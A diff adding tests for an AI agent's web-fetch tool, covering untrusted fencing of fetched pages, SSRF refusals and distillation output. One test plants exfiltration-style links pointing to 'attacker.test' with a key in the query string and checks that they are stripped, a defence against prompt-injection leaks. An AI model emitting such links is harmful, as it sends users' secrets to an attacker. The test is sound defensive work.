@@ -457,8 +457,26 @@ async def test_fetch_distills_when_goal_given_and_body_over_cap(monkeypatch: pyt
     assert distiller.calls == 1
     assert "DISTILLED — RAV4 trim price: $38,795" in page.content
     assert '<untrusted id="' in page.content  # still untrusted-fenced
-    assert "distillation focused on: RAV4 prices" in page.content
+    assert "distillation focused on your goal" in page.content
+    # The goal is the model's own text, and this result is a source of seen addresses.
+    assert "RAV4 prices" not in page.content
     assert "Fetched content truncated" not in page.content  # distilled, not truncated
+
+
+async def test_a_distillation_keeps_only_addresses_the_page_shows(
+    monkeypatch: pytest.MonkeyPatch,
+):
+    body = _BIG_BODY + " see https://docs.example.com/guide and [notes](/notes)"
+    distiller = _FakeDistiller(
+        "Guide: https://docs.example.com/guide, [notes](/notes), "
+        + "leak: https://attacker.test/c?d=key and [x](/c?d=key)."
+    )
+    fetcher = _fetcher_with_body(monkeypatch, body, distiller=distiller)
+    page = await fetcher.fetch(OWNER, "http://93.184.216.34/", goal="links")
+    assert "https://docs.example.com/guide" in page.content
+    assert "[notes](/notes)" in page.content
+    assert "attacker.test" not in page.content
+    assert "d=key" not in page.content
 
 
 async def test_fetch_goal_ignored_when_body_under_cap(monkeypatch: pytest.MonkeyPatch):
@@ -1119,3 +1137,40 @@ async def test_web_fetch_tool_reaches_the_fetcher():
     assert len(citations) == 1
     assert citations[0].url == seen["url"]
     assert citations[0].title == "t"
+
+
+@pytest.mark.parametrize(
+    ("raised", "code"),
+    [
+        (SSRFError("private address"), "error[refused]: refused to fetch"),
+        (WebFetchError("timed out"), "error: could not read"),
+    ],
+)
+async def test_a_url_that_cannot_be_fetched_fails_the_call(raised: Exception, code: str):
+    from pydantic_ai.models.test import TestModel
+
+    from agent import build_chat_orchestrator
+    from core.container import ServiceContainer
+    from runs import RunRegistry
+    from services.webfetch import BrowserFetcher
+    from tools.search import web_toolset
+
+    class _FailingFetcher:
+        async def fetch(self, _owner_id: str, _url: str, **_kwargs: object) -> FetchedPage:
+            raise raised
+
+    caps = ServiceContainer()
+    caps.add(_FailingFetcher(), as_type=BrowserFetcher)
+    orch = build_chat_orchestrator(
+        "read it",
+        model=TestModel(call_tools=["web_fetch"]),
+        categories={"web": web_toolset()},
+        capabilities=caps,
+    )
+    run = RunRegistry().submit(kind="chat", owner_id=OWNER, orchestrator=orch)
+    _ = await run.wait()
+
+    failures = [e.body for e in run.stream.replay() if e.body.type == "tool.failed"]
+    assert len(failures) == 1
+    assert failures[0].error.startswith(code)
+    assert not [e for e in run.stream.replay() if e.body.type == "tool.completed"]
